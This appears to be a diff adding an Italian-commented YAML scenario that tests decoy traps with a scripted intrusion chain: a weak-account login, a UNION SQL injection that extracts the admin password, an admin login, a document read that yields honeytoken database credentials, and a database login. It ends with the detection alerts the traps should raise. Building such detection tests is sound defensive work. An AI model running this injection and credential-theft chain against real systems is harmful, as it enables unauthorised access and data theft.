@@ -1,0 +1,91 @@
+# Catena a due esche: dal pannello web al database.
+# L'attaccante entra nel pannello con un account debole, con una SQL injection ruba la password
+# dell'amministratore, entra come admin e con un path traversal legge un documento che contiene
+# l'honeytoken HT-01 (le credenziali del database). Con quelle si collega al database esca.
+# È la prova del passo 3: una catena percorre due esche senza intervento manuale.
+scenario_id: web-db
+description: Pannello web (SQL injection e path traversal) poi accesso al database con HT-01
+allowed_targets:
+  - intranet.local:80
+  - db-prod.internal:5432
+
+# Credenziali di partenza: un account a bassi privilegi del pannello (dati dell'esca, non segreti).
+vars:
+  web_user: l.caputo
+  web_password: Primavera26
+
+steps:
+  # 1. Login con l'account debole. Il login riuscito risponde 302 (redirect); uno fallito resta 200,
+  #    quindi expected_status 302 fa fallire lo step se la password è sbagliata.
+  - id: login-debole
+    type: http
+    target: intranet.local:80
+    method: POST
+    path: /login
+    form:
+      username: ${web_user}
+      password: ${web_password}
+    expected_status: 302
+    timeout_seconds: 15
+
+  # 2. SQL injection nella ricerca clienti: la UNION aggiunge ai risultati la tabella degli utenti
+  #    del pannello. La riga di admin è "<td>admin</td>" seguita dalla cella con la sua password.
+  - id: ruba-password-admin
+    type: http
+    target: intranet.local:80
+    method: GET
+    path: /clienti
+    query:
+      q: "zzz' UNION SELECT 0, username, password, ruolo FROM utenti_pannello --"
+    expected_status: 200
+    timeout_seconds: 15
+    extract:
+      admin_pw: "<td>admin</td>\\s*<td>([^<]+)</td>"
+
+  # 3. Login come admin con la password rubata.
+  - id: login-admin
+    type: http
+    target: intranet.local:80
+    method: POST
+    path: /login
+    form:
+      username: admin
+      password: ${admin_pw}
+    expected_status: 302
+    timeout_seconds: 15
+
+  # 4. Path traversal nel download documenti: legge il file con l'honeytoken HT-01.
+  - id: leggi-honeytoken
+    type: http
+    target: intranet.local:80
+    method: GET
+    path: /documenti/scarica
+    query:
+      nome: accesso-db-backup.txt
+    expected_status: 200
+    timeout_seconds: 15
+    extract:
+      ht01: "Password:\\s*(\\S+)"
+
+  # 5. Accesso al database esca con HT-01: seconda esca. Legge i clienti; la scrittura è negata.
+  - id: accesso-database
+    type: db
+    target: db-prod.internal:5432
+    user: backup
+    password: ${ht01}
+    database: gestionale
+    query: SELECT count(*) FROM clienti
+    timeout_seconds: 15
+
+# Allarmi attesi (confermare con Libera i nomi delle tecniche):
+#   T1190 Exploit Public-Facing Application (SQL injection, path traversal sul pannello web)
+#   T1552.001 Credentials In Files (HT-01 nel documento)
+#   T1078 Valid Accounts (accesso al database con le credenziali trovate)
+expected:
+  alerts:
+    - technique: T1190
+      trap: web
+    - technique: T1552.001
+      trap: web
+    - technique: T1078
+      trap: db
